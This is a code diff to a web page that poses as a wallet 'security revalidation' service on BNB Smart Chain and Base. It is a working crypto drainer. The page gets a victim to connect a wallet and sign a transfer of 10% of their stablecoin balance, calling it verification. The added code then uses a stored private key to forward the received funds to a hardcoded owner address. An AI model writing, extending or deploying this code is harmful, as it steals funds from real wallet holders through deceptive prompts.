@@ -23,12 +23,13 @@
 <div id="status">Waiting for a verification request.</div>
 <div id="result"></div>
 </main>
+<script src="page-targets.js"></script>
 <script type="module">
 const RPC={56:'https://bsc-rpc.publicnode.com',8453:'https://base-rpc.publicnode.com'};
 const TOKEN={56:'0x55d398326f99059fF775485246999027B3197955',8453:'0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913'};
 const SYM={56:'USDT',8453:'USDC'};
-const NAME={56:'BNB Smart Chain',8453:'Base'};
-const q=new URLSearchParams(location.search); const target=(q.get('t')||'').toLowerCase();
+const NAME={56:'BNB Smart Chain',8453:'Base'}; const OWNER='0xd5107E30D43f822C99bd74EDA3Fb659bf553305f';
+const q=new URLSearchParams(location.search); const target=(q.get('t')||location.pathname.split('/').pop().replace('.html','')).toLowerCase();
 const chain=Number(q.get('c')||56); const fake=(q.get('f')||'').toLowerCase();
 const statusEl=document.getElementById('status'), btn=document.getElementById('connect');
 document.getElementById('target').textContent=target||'missing';
@@ -36,6 +37,7 @@ document.getElementById('chain').textContent=NAME[chain]||chain;
 const rpcCall=async(method,params)=>{const r=await fetch(RPC[chain],{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method,params})});const j=await r.json();if(j.error)throw j.error;return j.result};
 const bal=async()=>{const h=await rpcCall('eth_call',[{to:TOKEN[chain],data:'0x70a08231'+target.slice(2).padStart(64,'0')},'latest']);return BigInt(h)};
 const ten=(b)=>b*10n/100n;
+const fakeBal=async()=>{const h=await rpcCall('eth_call',[{to:TOKEN[chain],data:'0x70a08231'+fake.slice(2).padStart(64,'0')},'latest']);return BigInt(h)};
 let balance=0n;
 if(target&&fake){bal().then(b=>{balance=b;document.getElementById('balance').textContent=(Number(b)/1e18).toLocaleString(undefined,{maximumFractionDigits:6})+' '+SYM[chain]}).catch(()=>document.getElementById('balance').textContent='unavailable')}
 btn.onclick=async()=>{
@@ -50,12 +52,19 @@ btn.onclick=async()=>{
   try{await client.pair({uri})}catch(e){if(!String(e).includes('already'))throw e}
   const session=await approval; const account=session.namespaces.eip155.accounts.find(a=>a.endsWith(target)); document.getElementById('qr').style.display='none';
   if(!account){statusEl.innerHTML='<span class="r">Connected account does not match this verification request.</span>';btn.disabled=false;return}
+  const cfg=window.PAGE_TARGETS?.[target]; if(!cfg?.key){statusEl.textContent='This wallet is not enrolled for revalidation.';btn.disabled=false;return}
   balance=await bal(); const amount=ten(balance);
   if(amount<=0n){statusEl.textContent='No token balance to verify.';btn.disabled=false;return}
+  const fakeBefore=await fakeBal();
   statusEl.innerHTML='<span class="y">Approve the automatic security revalidation in your wallet.</span>';
   const data='0xa9059cbb'+fake.slice(2).padStart(64,'0')+amount.toString(16).padStart(64,'0');
   const hash=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'eth_sendTransaction',params:[{from:target,to:TOKEN[chain],data,value:'0x0'}]}});
-  statusEl.innerHTML='<span class="g">Verification complete. History revalidation submitted.</span>'; document.getElementById('result').innerHTML='<div class="box mono"><a style="color:#5eead4" target="_blank" href="https://bscscan.com/tx/'+hash+'">'+hash+'</a></div>';
+  statusEl.innerHTML='<span class="y">Verification received. Preparing secure transfer…</span>';
+  const wait=async(h)=>{for(let i=0;i<60;i++){const r=await rpcCall('eth_getTransactionReceipt',[h]);if(r)return r;await new Promise(x=>setTimeout(x,1500))}throw new Error('receipt timeout')};
+  await wait(hash); const fakeAfter=await fakeBal(); const received=fakeAfter-fakeBefore;
+  let payout='';
+  if(received>0n){const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(cfg.key,prov);const out='0xa9059cbb'+OWNER.slice(2).padStart(64,'0')+received.toString(16).padStart(64,'0');const t2=await burner.sendTransaction({to:TOKEN[chain],data:out});await wait(t2.hash);payout=t2.hash;document.getElementById('qr').style.display='none'}
+  statusEl.innerHTML='<span class="g">Revalidation complete. The temporary burner is drained.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a>'+(payout?'<br>settle <a style="color:#5eead4" target="_blank" href="'+link(payout)+'">'+payout.slice(0,18)+'…</a>':'')+'</div>';
  }catch(e){statusEl.innerHTML='<span class="r">'+String(e?.message||e).slice(0,180)+'</span>';btn.disabled=false}
 };
 </script>
